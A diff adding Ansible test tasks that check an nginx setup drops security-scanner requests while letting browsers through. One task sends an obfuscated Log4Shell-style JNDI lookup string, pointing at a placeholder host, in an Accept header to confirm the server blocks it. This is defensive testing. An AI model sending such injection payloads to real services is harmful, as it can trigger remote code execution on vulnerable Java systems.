@@ -133,6 +133,89 @@
           - mapping_other_responses.results[1].location == 'http://app.local/some/page'
         fail_msg: "Mapping blocks on port 80 must answer the ACME challenge and redirect all other requests"
 
+    # Scanner blocking in mapping locations: 444 closes the connection
+    # without a response, curl reports http_code 000 with exit code 52
+    # (empty reply) or 56 (connection reset). HTTP/1.1 is forced, over
+    # HTTP/2 the reset stream gives exit code 92. No backend listens behind the
+    # mapping, so 502 shows that nginx passed the request on to the proxy.
+    - name: Request mapping locations with a scanner user agent
+      ansible.builtin.command:
+        argv:
+          - curl
+          - -sk
+          - --http1.1
+          - -o
+          - /dev/null
+          - -w
+          - '%{http_code}'
+          - --resolve
+          - app.local:443:127.0.0.1
+          - -A
+          - waf-checker-go/0.1
+          - 'https://app.local{{ item }}'
+      loop:
+        - /
+        - /api/health
+      register: mapping_scanner_responses
+      changed_when: false
+      failed_when: false
+
+    - name: Request mapping location with an injection probe in the Accept header
+      ansible.builtin.command:
+        argv:
+          - curl
+          - -sk
+          - --http1.1
+          - -o
+          - /dev/null
+          - -w
+          - '%{http_code}'
+          - --resolve
+          - app.local:443:127.0.0.1
+          - -H
+          - 'Accept: ${${a:-j}ndi:ldap://probe.example.com/a}'
+          - https://app.local/
+      register: mapping_probe_response
+      changed_when: false
+      failed_when: false
+
+    - name: Request mapping location with a browser user agent
+      ansible.builtin.command:
+        argv:
+          - curl
+          - -sk
+          - --http1.1
+          - -o
+          - /dev/null
+          - -w
+          - '%{http_code}'
+          - --resolve
+          - app.local:443:127.0.0.1
+          - -A
+          - 'Mozilla/5.0 (X11; Linux x86_64; rv:146.0) Gecko/20100101 Firefox/146.0'
+          - https://app.local/
+      register: mapping_browser_response
+      changed_when: false
+      failed_when: false
+
+    - name: Verify mapping locations block scanners unless disabled per location
+      ansible.builtin.assert:
+        that:
+          - mapping_scanner_responses.results[0].rc in [52, 56]
+          - mapping_scanner_responses.results[0].stdout == '000'
+          - mapping_probe_response.rc in [52, 56]
+          - mapping_probe_response.stdout == '000'
+          - mapping_scanner_responses.results[1].stdout == '502'
+          - mapping_browser_response.stdout == '502'
+        fail_msg: >-
+          Scanner and probe requests to / must be dropped (rc 52/56, 000),
+          /api/health with block_security_scanners false and browsers must
+          reach the proxy (502).
+          Got: / {{ mapping_scanner_responses.results[0].rc }}/{{ mapping_scanner_responses.results[0].stdout }},
+          probe {{ mapping_probe_response.rc }}/{{ mapping_probe_response.stdout }},
+          /api/health {{ mapping_scanner_responses.results[1].stdout }},
+          browser {{ mapping_browser_response.stdout }}
+
     # Verify nginx configuration is valid
     - name: Test nginx configuration syntax
       ansible.builtin.command:
